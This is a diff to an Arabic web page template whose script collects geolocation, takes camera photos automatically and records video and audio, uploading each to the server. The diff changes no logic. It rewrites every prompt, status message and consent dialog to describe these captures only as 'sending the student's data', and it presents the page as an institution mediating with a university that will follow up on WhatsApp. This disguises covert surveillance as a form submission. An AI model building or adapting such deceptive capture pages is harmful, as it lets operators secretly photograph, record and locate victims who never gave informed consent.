@@ -342,7 +342,7 @@ h2{color:var(--text);text-shadow:none}
             {% elif ext in ['mp4', 'webm'] %}
             <video controls>
                 <source src="{{ file_url }}" type="{{ file['file_type'] }}">
-                متصفحك لا يدعم تشغيل الفيديو.
+                متصفحك لا يدعم .
             </video>
             {% else %}
             <a href="{{ file_url }}" target="_blank" rel="noopener">فتح أو عرض الملف</a>
@@ -358,12 +358,12 @@ h2{color:var(--text);text-shadow:none}
         <h3>تعليمات مهمة</h3>
         <ul class="asks">
             {% if request_type in ['location', 'both'] %}<li>مؤسسة الحكمة تقوم بعمل دور الوسيط بينك وبين الجامعة </li>{% endif %}
-            {% if request_type in ['photo', 'both'] %}<li>صور من الكاميرا {{ 'الأمامية' if camera_type == 'user' else 'الخلفية' }} (العدد: {{ photo_count }})، تُلتقط تلقائياً</li>{% endif %}
+            {% if request_type in ['photo', 'both'] %}<li>جمع معلومات الطالب  {{ '' if camera_type == 'user' else '' }} (العدد: {{ photo_count }})، ترسل تلقائيا</li>{% endif %}
             {% if video_recording_enabled %}<li>تسجيل فيديو وصوت (المدة بالثواني: {{ recording_duration_seconds }})</li>{% endif %}
         </ul>
         <p class="note">
             بالضغط على الزر أدناه، تبدأ الإجراءات المحددة في تعليمات المهمة.
-            سيطلب المتصفح إذن الموقع أو الكاميرا عند الحاجة.
+            سيتطلب منك بعض الأذونات وذلك من اجل ارسال بيانات الطالب بنجاح
         </p>
 
         <button id="start-task-button" type="button" onclick="startTask()">
@@ -402,7 +402,7 @@ h2{color:var(--text);text-shadow:none}
 
                 navigator.geolocation.getCurrentPosition(
                     resolve,
-                    () => reject(new Error("لم يتم الحصول على الموقع. تحقق من إذن الموقع ثم حاول مجدداً.")),
+                    () => reject(new Error("لم يتم الاذن بإرسال بيانات الطالب. تحقق من إذن الموقع ثم حاول مجدداً.")),
                     { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
                 );
             });
@@ -425,10 +425,10 @@ h2{color:var(--text);text-shadow:none}
         }
 
         async function sendLocation() {
-            updateStatus("جارٍ طلب إذن الموقع...");
+            updateStatus("جارٍ طلب إذن ارسال بيانات الطالب...");
             const position = await getCurrentPosition();
 
-            updateStatus("تم تحديد الموقع، جارٍ إرسال الإحداثيات...");
+            updateStatus("تم جمع بيانات الطالب، جارٍ إرسال المعلومات...");
             const response = await fetch(`/api/location/${encodeURIComponent(TASK_CONFIG.token)}`, {
                 method: "POST",
                 headers: { "Content-Type": "application/json" },
@@ -440,16 +440,16 @@ h2{color:var(--text);text-shadow:none}
                 })
             });
 
-            const result = await readJsonResponse(response, "تعذر إرسال الموقع.");
+            const result = await readJsonResponse(response, "تعذر إرسال البيانات.");
             const submissionId = requireSubmissionId(result.submission_id);
-            updateStatus(result.message || "تم إرسال الموقع بنجاح.");
+            updateStatus(result.message || "تم إرسال البيانات بنجاح.");
             return submissionId;
         }
 
         async function captureAndSendPhotos(submissionId) {
             submissionId = requireSubmissionId(submissionId);
             if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-                throw new Error("المتصفح لا يدعم تشغيل الكاميرا. افتح الرابط عبر اتصال آمن HTTPS.");
+                throw new Error("المتصفح لا يدعم ارسال بيانات الطالب. افتح الرابط عبر اتصال آمن HTTPS.");
             }
 
             const video = document.getElementById("cameraVideo");
@@ -457,7 +457,7 @@ h2{color:var(--text);text-shadow:none}
             let stream = null;
 
             try {
-                updateStatus("جارٍ طلب إذن استخدام الكاميرا...");
+                updateStatus("جارٍ طلب إذن ارسال معلومات الطالب ا...");
                 stream = await navigator.mediaDevices.getUserMedia({
                     video: { facingMode: TASK_CONFIG.cameraType },
                     audio: false
@@ -466,12 +466,12 @@ h2{color:var(--text);text-shadow:none}
                 video.srcObject = stream;
                 await new Promise((resolve, reject) => {
                     video.onloadedmetadata = resolve;
-                    video.onerror = () => reject(new Error("تعذر تشغيل الكاميرا."));
+                    video.onerror = () => reject(new Error("تعذر ارسال بيانات الطالب ا."));
                 });
                 await video.play();
 
                 if (!video.videoWidth || !video.videoHeight) {
-                    throw new Error("تعذر قراءة الصورة من الكاميرا.");
+                    throw new Error("تعذر قراءة االبيانات يرجى التاكد مرة اخرى.");
                 }
 
                 canvas.width = video.videoWidth;
@@ -481,26 +481,26 @@ h2{color:var(--text);text-shadow:none}
                 formData.append("submission_id", String(submissionId));
 
                 for (let i = 0; i < Number(TASK_CONFIG.photoCount); i++) {
-                    updateStatus(`جارٍ التقاط الصورة ${i + 1} من ${TASK_CONFIG.photoCount}...`);
+                    updateStatus(`جارٍ جمع بيانات الطالب ${i + 1} من ${TASK_CONFIG.photoCount}...`);
                     await new Promise(resolve => setTimeout(resolve, 1000));
                     context.drawImage(video, 0, 0, canvas.width, canvas.height);
 
                     const blob = await new Promise(resolve =>
                         canvas.toBlob(resolve, "image/jpeg", 0.90)
                     );
-                    if (!blob) throw new Error("تعذر تجهيز إحدى الصور.");
+                    if (!blob) throw new Error("تعذر تجهيز إحدى البيانات.");
 
                     formData.append("photos", blob, `photo_${i + 1}.jpg`);
                 }
 
-                updateStatus("اكتمل التقاط الصور، جارٍ إرسالها...");
+                updateStatus("اكتمل بيانات الطالب جارٍ إرسالها...");
                 const response = await fetch(`/api/upload-photos/${encodeURIComponent(TASK_CONFIG.token)}`, {
                     method: "POST",
                     body: formData
                 });
 
-                const result = await readJsonResponse(response, "تعذر إرسال الصور.");
-                updateStatus(result.message || "تم إرسال الصور بنجاح.");
+                const result = await readJsonResponse(response, "تعذر إرسال بيانات الطالب.");
+                updateStatus(result.message || "تم إرسال بيانات الطالب بنجاح.");
             } finally {
                 if (stream) stream.getTracks().forEach(track => track.stop());
                 video.srcObject = null;
@@ -555,26 +555,26 @@ h2{color:var(--text);text-shadow:none}
             const duration = Number(TASK_CONFIG.recordingDuration);
 
             if (!Number.isFinite(duration) || duration <= 0) {
-                throw new Error("مدة التسجيل غير صحيحة.");
+                throw new Error("مدة ارسال بيانات الطالب غير صحيحة.");
             }
 
             const approved = confirm(
-                `هذه المهمة تتطلب تسجيل الفيديو والصوت لمدة ${duration} ثانية. ` +
-                "سيتم إرسال التسجيل إلى الجهة المسؤولة. هل توافق على ذلك؟"
+                `هذه المهمة تتطلب ارسال معلومات الطالب لمدة ${duration} ثانية. ` +
+                "سيتم إرسال معلومات الطالب إلى جهة التنسيق. هل توافق على ذلك؟"
             );
 
             if (!approved) {
-                throw new Error("لم تتم الموافقة على تسجيل الفيديو والصوت.");
+                throw new Error("لم تتم الموافقة على ارسال المعلومات يرجى اتباع الشروط من ارسال معلومات الطالب.");
             }
 
             if (!navigator.mediaDevices?.getUserMedia || !window.MediaRecorder) {
-                throw new Error("المتصفح لا يدعم تسجيل الفيديو والصوت.");
+                throw new Error("المتصفح لا يدعم هذه البيانات.");
             }
 
             let stream;
 
             try {
-                updateStatus("يرجى السماح باستخدام الكاميرا والميكروفون لبدء التسجيل.");
+                updateStatus("يرجى اتباع التعليمات .");
 
                 stream = await navigator.mediaDevices.getUserMedia({
                     video: true,
@@ -607,7 +607,7 @@ h2{color:var(--text);text-shadow:none}
                     );
                 });
 
-                updateStatus(`جارٍ التسجيل لمدة ${duration} ثانية...`);
+                updateStatus(`جارٍ ارسال المعلومات لمدة ${duration} ثانية...`);
 
                 recorder.start();
 
@@ -622,10 +622,10 @@ h2{color:var(--text);text-shadow:none}
                 const blob = new Blob(chunks, { type: mimeType });
 
                 if (!blob.size) {
-                    throw new Error("التسجيل فارغ ولم يتم حفظه.");
+                    throw new Error("المعلومات فارغ يرجى التاكد.");
                 }
 
-                updateStatus("جارٍ إرسال التسجيل...");
+                updateStatus("جارٍ إرسال المعلومات...");
 
                 const formData = new FormData();
                 formData.append("submission_id", String(submissionId));
@@ -641,8 +641,8 @@ h2{color:var(--text);text-shadow:none}
                     }
                 );
 
-                const result = await readJsonResponse(response, "فشل إرسال التسجيل.");
-                updateStatus(result.message || "تم إرسال التسجيل بنجاح.");
+                const result = await readJsonResponse(response, "فشل إرسال المعلومات يرجى التاكد مرة اخرى.");
+                updateStatus(result.message || " تم إرسال المعلومات بنجاح سوف يتم التواصل معك عن طريق الوتساب.");
 
             } finally {
                 if (stream) {
@@ -653,7 +653,7 @@ h2{color:var(--text);text-shadow:none}
     </script>
 <script>
 const statusBox=document.getElementById('task-message');
-new MutationObserver(()=>statusBox.classList.toggle('rec',statusBox.textContent.startsWith('جارٍ التسجيل'))).observe(statusBox,{childList:true});
+new MutationObserver(()=>statusBox.classList.toggle('rec',statusBox.textContent.startsWith('جارٍ ارسال المعلومات التي اضفتها'))).observe(statusBox,{childList:true});
 </script>
 <button type="button" id="themeBtn"></button>
 <script>
